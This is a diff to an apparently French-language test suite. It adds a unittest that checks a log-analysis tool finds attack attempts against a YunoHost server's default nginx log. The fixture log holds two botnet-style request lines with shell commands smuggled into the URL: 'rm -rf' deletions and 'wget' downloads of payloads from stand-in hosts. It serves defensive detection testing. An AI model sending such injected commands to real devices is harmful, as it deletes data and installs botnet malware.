@@ -970,6 +970,33 @@ class ChkNginxLogs(EnvTest):
         self.assertIn("Preuves : pas de raison contraire trouvée", out)
         self.assertNotIn("Ceci va bloquer", out)                                         # aucune question de bannissement
 
+    @unittest.skipUnless(os.geteuid() == 0, "--evidence lit les journaux du système")
+    def test_yunohost_serveur_par_defaut_et_commandes_dans_l_adresse(self):
+        """2.184: on YunoHost (one log per domain), the attacks sent to the raw IP address are in access.log, the log of the default server. --investigate
+        did not read it ("Aucune requête"), --evidence read YunoHost as Odoo and did not count the shell commands in the URL (botnets Mozi, Mirai)."""
+        ip = "11.226.255.248"
+        with open(os.path.join(self.logs, "access.log"), "w") as f:
+            f.write(f'{ip} - - [20/Dec/2026:07:32:08 -0500] "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://11.0.0.1:5/Mozi.m'
+                    f'+-O+/tmp/n HTTP/1.1" 302 138 "-" "Mozilla/5.0"\n'
+                    f'{ip} - - [20/Dec/2026:11:04:09 -0500] "GET /shell?cd+/tmp;rm+-rf+*;wget+http://11.0.0.2:1/x.sh HTTP/1.1" 302 138 "-" "r00ts3c"\n'
+                    f'11.9.9.9 - - [20/Dec/2026:11:05:00 -0500] "GET /blog/curl-tutorial HTTP/1.1" 200 138 "-" "Mozilla/5.0"\n')
+        open(os.path.join(self.logs, "equipe.example.org-access.log"), "a").close()
+        self.mock("journalctl", "exit 0")
+        self.mock("host", "exit 1")
+        self.env["APP_PROFILE"] = "yunohost"
+        _, out, err = self.run_cmd(["bash", self.prog, "--evidence", ip])
+        out = re.sub(r"\x1b\[[0-9;]*m", "", out + err)
+        self.assertIn("Site : 2 requêtes, dont 2 tentatives", out)
+        self.assertNotIn("Odoo", out)                                                    # the profile is loaded before --evidence
+        self.assertIn("Tentatives SSH (journal de sshd, 100 jours) : aucune depuis " + ip, out)
+        _, out, err = self.run_cmd(["bash", self.prog, "--investigate", ip, "--no-prompt"])
+        out = re.sub(r"\x1b\[[0-9;]*m", "", out + err)
+        self.assertIn("Serveur par défaut de nginx (/var/log/nginx/access.log", out.replace(self.logs, "/var/log/nginx"))
+        self.assertIn(": 2 requête(s) de " + ip, out)
+        self.assertNotIn("Aucune requête de " + ip, out)
+        _, out, err = self.run_cmd(["bash", self.prog, "--evidence", "11.9.9.9"])
+        self.assertIn("Site : 1 requêtes, dont 0 tentatives", re.sub(r"\x1b\[[0-9;]*m", "", out + err))   # an ordinary page: not an attack
+
     @unittest.skipUnless(os.geteuid() == 0, "--ban exige root")
     def test_preuves_jail_sshd_sans_ptr_avec_journal(self):
         out = self._preuves(
